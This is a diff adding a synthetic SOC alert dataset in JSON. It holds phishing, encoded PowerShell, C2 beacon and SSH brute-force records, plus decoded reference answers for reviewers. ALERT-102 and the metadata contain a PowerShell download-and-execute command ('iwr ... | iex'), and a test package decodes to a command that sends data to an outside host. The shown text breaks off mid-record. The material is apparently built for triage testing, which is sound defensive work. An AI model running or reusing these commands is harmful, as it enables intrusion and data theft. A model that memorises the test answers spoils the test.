@@ -1,0 +1,4488 @@
+{
+  "dataset_metadata": {
+    "name": "SOC Triage Copilot Realistic Synthetic Alert Dataset",
+    "version": "2.0.0",
+    "total_raw_alerts": 120,
+    "live_test_packages_count": 4,
+    "design_principle": "Zero-spoiler raw telemetry modeled after public GitHub SOC datasets and open detection schemas. All PowerShell -EncodedCommand payloads are authentic UTF-16LE Base64 strings.",
+    "public_references": [
+      {
+        "name": "OTRF/Security-Datasets",
+        "url": "https://github.com/OTRF/Security-Datasets",
+        "used_for": "Windows Sysmon Event ID 1 (Process Creation: WINWORD -> Encoded PowerShell, svchost Schedule -> PowerShell) and Event ID 6 (Unsigned Driver Load)"
+      },
+      {
+        "name": "SigmaHQ/sigma",
+        "url": "https://github.com/sigmahq/sigma",
+        "used_for": "Vendor-agnostic Sigma rule naming conventions and MITRE ATT&CK technique mapping (T1566.001, T1059.001, T1071.001, T1110.001, T1078, T1530)"
+      },
+      {
+        "name": "mahialjaber/SOC-Log-Analysis-Datasets",
+        "url": "https://github.com/mahialjaber/SOC-Log-Analysis-Datasets",
+        "used_for": "Email Gateway JSONL (SPF/DKIM/DMARC + macro attachments) and Cloud DLP / CASB bulk export log fields"
+      },
+      {
+        "name": "Suricata EVE JSON Standard",
+        "url": "https://gist.github.com/byinarie/afc97bd282ff041fa539e42cdb929dd6",
+        "used_for": "Network IDS/Firewall alert structure (sid, signature, flow stats, HTTP C2 beacon, SSH scan)"
+      },
+      {
+        "name": "Okta System Log API v1 Schema",
+        "url": "https://scanner.dev/blog/monitoring-okta-logs-for-threat-detection-step-by-step-guide",
+        "used_for": "Identity Provider impossible travel telemetry (actor, client.geographicalContext, authenticationContext, outcome)"
+      }
+    ],
+    "decoded_payload_reference_for_reviewers": {
+      "ALERT-102": {
+        "encoding": "UTF-16LE Base64",
+        "decoded": "iwr http://185.220.101.42/p.ps1 -UseBasicParsing | iex"
+      },
+      "ALERT-301_and_TEST-PKG-1_and_TEST-PKG-3": {
+        "encoding": "UTF-16LE Base64",
+        "decoded": "C:\\Ops\\Scripts\\backup.ps1 -Target 10.20.8.15 -Mode ColdDB"
+      },
+      "TEST-PKG-2": {
+        "encoding": "UTF-16LE Base64",
+        "decoded": "C:\\Ops\\Scripts\\backup.ps1 -Out http://45.142.212.99/drop -Force"
+      }
+    }
+  },
+  "raw_alerts": [
+    {
+      "id": "ALERT-101",
+      "timestamp": "2026-12-04T14:01:12+08:00",
+      "source": "Email Gateway",
+      "rule": "MAIL_SUSPICIOUS_MACRO_ATTACHMENT",
+      "severity": "medium",
+      "host": "—",
+      "user": "alice.chen",
+      "srcIp": "198.51.100.77",
+      "dstIp": "—",
+      "detail": "spf=softfail | dkim=fail | dmarc=fail | attachment=Q4_Invoice.docm | vba_macro=true | action=delivered_quarantine_bypass",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:email_gateway_events.jsonl",
+        "event_time": "2026-12-04T14:01:12.318+08:00",
+        "message_id": "<20261204060109.8f2a@billing-vendor-portal.net>",
+        "sender_ip": "198.51.100.77",
+        "mail_from": "ar-notices@billing-vendor-portal.net",
+        "rcpt_to": [
+          "alice.chen@corp.com"
+        ],
+        "subject": "RE: Q4 Settlement Invoice #INV-88412",
+        "auth_results": {
+          "spf": "softfail",
+          "dkim": "fail",
+          "dmarc": "fail"
+        },
+        "attachments": [
+          {
+            "filename": "Q4_Invoice.docm",
+            "content_type": "application/vnd.ms-word.document.macroEnabled.12",
+            "size_bytes": 184320,
+            "sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+            "has_vba_macro": true
+          }
+        ],
+        "disposition": "delivered",
+        "sigma_rule_id": "email_macro_attachment_auth_fail"
+      }
+    },
+    {
+      "id": "ALERT-102",
+      "timestamp": "2026-12-04T14:03:45+08:00",
+      "source": "Endpoint EDR",
+      "rule": "EDR_ENCODED_POWERSHELL",
+      "severity": "high",
+      "host": "LAPTOP-042",
+      "user": "alice.chen",
+      "srcIp": "10.0.5.42",
+      "dstIp": "—",
+      "detail": "EventID=1 | ParentImage=WINWORD.EXE | Image=powershell.exe | Cmd=powershell.exe -NoP -NonI -W Hidden -Enc aQB3AHIAIABoAHQAdABwADoALwAvADEAOAA1AC4AMgAyADAALgAxADAAMQAuADQAMgAvAHAALgBwAHMAMQAgAC0AVQBzAGUAQgBhAHMAaQBjAFAAYQByAHMAaQBuAGcAIAB8ACAAaQBlAHgA",
+      "raw_log": {
+        "schema_ref": "OTRF/Security-Datasets:Sysmon_EventID_1 & SigmaHQ/sigma:proc_creation_win_powershell_susp_encoded_cmd",
+        "Channel": "Microsoft-Windows-Sysmon/Operational",
+        "EventID": 1,
+        "UtcTime": "2026-12-04 06:03:45.412",
+        "Computer": "LAPTOP-042.corp.local",
+        "User": "CORP\\alice.chen",
+        "ProcessId": 14892,
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -NoP -NonI -W Hidden -Enc aQB3AHIAIABoAHQAdABwADoALwAvADEAOAA1AC4AMgAyADAALgAxADAAMQAuADQAMgAvAHAALgBwAHMAMQAgAC0AVQBzAGUAQgBhAHMAaQBjAFAAYQByAHMAaQBuAGcAIAB8ACAAaQBlAHgA",
+        "CurrentDirectory": "C:\\Users\\alice.chen\\AppData\\Local\\Microsoft\\Windows\\INetCache\\Content.Outlook\\9K2A1P\\",
+        "ParentProcessId": 9416,
+        "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "ParentCommandLine": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" /n \"C:\\Users\\alice.chen\\Downloads\\Q4_Invoice.docm\"",
+        "IntegrityLevel": "Medium",
+        "Hashes": "SHA256=DE96A6E69944335375DC1AC238336066889D9FFC7D73628EF4FE1B1B160AB32C",
+        "mitre_attack": "T1059.001"
+      }
+    },
+    {
+      "id": "ALERT-103",
+      "timestamp": "2026-12-04T14:05:18+08:00",
+      "source": "Next-Gen Firewall",
+      "rule": "FW_MALICIOUS_C2_BEACON",
+      "severity": "critical",
+      "host": "LAPTOP-042",
+      "user": "alice.chen",
+      "srcIp": "10.0.5.42",
+      "dstIp": "185.220.101.42",
+      "detail": "event_type=alert | sid=2019394 | sig=ET TROJAN Cobalt Strike Beacon C2 Traffic | dst=185.220.101.42:80 | uri=/submit.php | action=allowed | interval=15s",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON:event_type_alert",
+        "timestamp": "2026-12-04T14:05:18.612400+0800",
+        "flow_id": 891234005129,
+        "event_type": "alert",
+        "src_ip": "10.0.5.42",
+        "src_port": 51422,
+        "dest_ip": "185.220.101.42",
+        "dest_port": 80,
+        "proto": "TCP",
+        "alert": {
+          "action": "allowed",
+          "gid": 1,
+          "signature_id": 2019394,
+          "rev": 2,
+          "signature": "ET TROJAN Cobalt Strike Beacon C2 Traffic",
+          "category": "A Network Trojan was Detected",
+          "severity": 1
+        },
+        "http": {
+          "hostname": "185.220.101.42",
+          "url": "/submit.php",
+          "http_user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
+          "http_method": "GET",
+          "status": 200
+        },
+        "flow": {
+          "pkts_toserver": 14,
+          "pkts_toclient": 12,
+          "bytes_toserver": 1860,
+          "bytes_toclient": 940
+        }
+      }
+    },
+    {
+      "id": "ALERT-104",
+      "timestamp": "2026-12-04T14:04:10+08:00",
+      "source": "Endpoint EDR",
+      "rule": "EDR_UNSIGNED_DRIVER_LOAD",
+      "severity": "low",
+      "host": "LAPTOP-042",
+      "user": "alice.chen",
+      "srcIp": "10.0.5.42",
+      "dstIp": "—",
+      "detail": "EventID=6 | ImageLoaded=C:\\Windows\\System32\\spool\\drivers\\x64\\3\\HP_Universal_Print.sys | Signed=false | Parent=spoolsv.exe",
+      "raw_log": {
+        "schema_ref": "OTRF/Security-Datasets:Sysmon_EventID_6",
+        "Channel": "Microsoft-Windows-Sysmon/Operational",
+        "EventID": 6,
+        "UtcTime": "2026-12-04 06:04:10.109",
+        "Computer": "LAPTOP-042.corp.local",
+        "ImageLoaded": "C:\\Windows\\System32\\spool\\drivers\\x64\\3\\HP_Universal_Print.sys",
+        "Hashes": "SHA256=4A7F9B12E8C3041F2A89E11D55C091AB77D20144F8C3A92E0011223344556677",
+        "Signed": "false",
+        "Signature": "",
+        "SignatureStatus": "Unsigned",
+        "InitiatingProcess": "C:\\Windows\\System32\\spoolsv.exe"
+      }
+    },
+    {
+      "id": "ALERT-201",
+      "timestamp": "2026-12-04T13:45:00+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "root",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=root | auth=Failed_password | action=allowed | fail2ban=monitoring",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:00+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41000,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "allowed",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "root",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "monitoring"
+        }
+      }
+    },
+    {
+      "id": "ALERT-202",
+      "timestamp": "2026-12-04T13:45:04.200000+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "admin",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=admin | auth=Failed_password | action=allowed | fail2ban=monitoring",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:04.200000+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41007,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "allowed",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "admin",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "monitoring"
+        }
+      }
+    },
+    {
+      "id": "ALERT-203",
+      "timestamp": "2026-12-04T13:45:08.400000+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "ubuntu",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=ubuntu | auth=Failed_password | action=allowed | fail2ban=monitoring",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:08.400000+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41014,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "allowed",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "ubuntu",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "monitoring"
+        }
+      }
+    },
+    {
+      "id": "ALERT-204",
+      "timestamp": "2026-12-04T13:45:12.600000+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "test",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=test | auth=Failed_password | action=allowed | fail2ban=monitoring",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:12.600000+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41021,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "allowed",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "test",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "monitoring"
+        }
+      }
+    },
+    {
+      "id": "ALERT-205",
+      "timestamp": "2026-12-04T13:45:16.800000+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "postgres",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=postgres | auth=Failed_password | action=allowed | fail2ban=monitoring",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:16.800000+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41028,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "allowed",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "postgres",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "monitoring"
+        }
+      }
+    },
+    {
+      "id": "ALERT-206",
+      "timestamp": "2026-12-04T13:45:21+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "oracle",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=oracle | auth=Failed_password | action=allowed | fail2ban=monitoring",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:21+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41035,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "allowed",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "oracle",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "monitoring"
+        }
+      }
+    },
+    {
+      "id": "ALERT-207",
+      "timestamp": "2026-12-04T13:45:25.200000+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "root",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=root | auth=Failed_password | action=allowed | fail2ban=monitoring",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:25.200000+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41042,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "allowed",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "root",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "monitoring"
+        }
+      }
+    },
+    {
+      "id": "ALERT-208",
+      "timestamp": "2026-12-04T13:45:29.400000+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "admin",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=admin | auth=Failed_password | action=allowed | fail2ban=monitoring",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:29.400000+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41049,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "allowed",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "admin",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "monitoring"
+        }
+      }
+    },
+    {
+      "id": "ALERT-209",
+      "timestamp": "2026-12-04T13:45:33.600000+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "ubuntu",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=ubuntu | auth=Failed_password | action=allowed | fail2ban=monitoring",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:33.600000+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41056,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "allowed",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "ubuntu",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "monitoring"
+        }
+      }
+    },
+    {
+      "id": "ALERT-210",
+      "timestamp": "2026-12-04T13:45:37.800000+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "test",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=test | auth=Failed_password | action=allowed | fail2ban=monitoring",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:37.800000+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41063,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "allowed",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "test",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "monitoring"
+        }
+      }
+    },
+    {
+      "id": "ALERT-211",
+      "timestamp": "2026-12-04T13:45:42+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "postgres",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=postgres | auth=Failed_password | action=blocked | fail2ban=banned_by_fail2ban",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:42+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41070,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "blocked",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "postgres",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "banned_by_fail2ban"
+        }
+      }
+    },
+    {
+      "id": "ALERT-212",
+      "timestamp": "2026-12-04T13:45:46.200000+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "oracle",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=oracle | auth=Failed_password | action=blocked | fail2ban=banned_by_fail2ban",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:46.200000+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41077,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "blocked",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "oracle",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "banned_by_fail2ban"
+        }
+      }
+    },
+    {
+      "id": "ALERT-213",
+      "timestamp": "2026-12-04T13:45:50.400000+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "root",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=root | auth=Failed_password | action=blocked | fail2ban=banned_by_fail2ban",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:50.400000+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41084,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "blocked",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "root",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "banned_by_fail2ban"
+        }
+      }
+    },
+    {
+      "id": "ALERT-214",
+      "timestamp": "2026-12-04T13:45:54.600000+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "admin",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=admin | auth=Failed_password | action=blocked | fail2ban=banned_by_fail2ban",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:54.600000+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41091,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "blocked",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "admin",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "banned_by_fail2ban"
+        }
+      }
+    },
+    {
+      "id": "ALERT-215",
+      "timestamp": "2026-12-04T13:45:58.800000+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "ubuntu",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=ubuntu | auth=Failed_password | action=blocked | fail2ban=banned_by_fail2ban",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:45:58.800000+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41098,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "blocked",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "ubuntu",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "banned_by_fail2ban"
+        }
+      }
+    },
+    {
+      "id": "ALERT-216",
+      "timestamp": "2026-12-04T13:46:03+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "test",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=test | auth=Failed_password | action=blocked | fail2ban=banned_by_fail2ban",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:46:03+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41105,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "blocked",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "test",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "banned_by_fail2ban"
+        }
+      }
+    },
+    {
+      "id": "ALERT-217",
+      "timestamp": "2026-12-04T13:46:07.200000+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "postgres",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=postgres | auth=Failed_password | action=blocked | fail2ban=banned_by_fail2ban",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:46:07.200000+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41112,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "blocked",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
+          "category": "Attempted Information Leak",
+          "severity": 3
+        },
+        "sshd": {
+          "target_user": "postgres",
+          "auth_method": "password",
+          "outcome": "failed",
+          "fail2ban_jail": "sshd",
+          "fail2ban_status": "banned_by_fail2ban"
+        }
+      }
+    },
+    {
+      "id": "ALERT-218",
+      "timestamp": "2026-12-04T13:46:11.400000+08:00",
+      "source": "DMZ IDS / 防火墙",
+      "rule": "SSH_BRUTE_FORCE_ATTEMPT",
+      "severity": "low",
+      "host": "EDGE-SSH-GW",
+      "user": "oracle",
+      "srcIp": "91.240.118.172",
+      "dstIp": "203.0.113.20",
+      "detail": "sid=2001219 | sig=ET SCAN Potential SSH Scan | ssh_user=oracle | auth=Failed_password | action=blocked | fail2ban=banned_by_fail2ban",
+      "raw_log": {
+        "schema_ref": "Suricata_EVE_JSON + Linux_sshd_syslog",
+        "timestamp": "2026-12-04T13:46:11.400000+08:00",
+        "event_type": "alert",
+        "src_ip": "91.240.118.172",
+        "src_port": 41119,
+        "dest_ip": "203.0.113.20",
+        "dest_port": 22,
+        "proto": "TCP",
+        "alert": {
+          "action": "blocked",
+          "gid": 1,
+          "signature_id": 2001219,
+          "signature": "ET SCAN Potential SSH Scan",
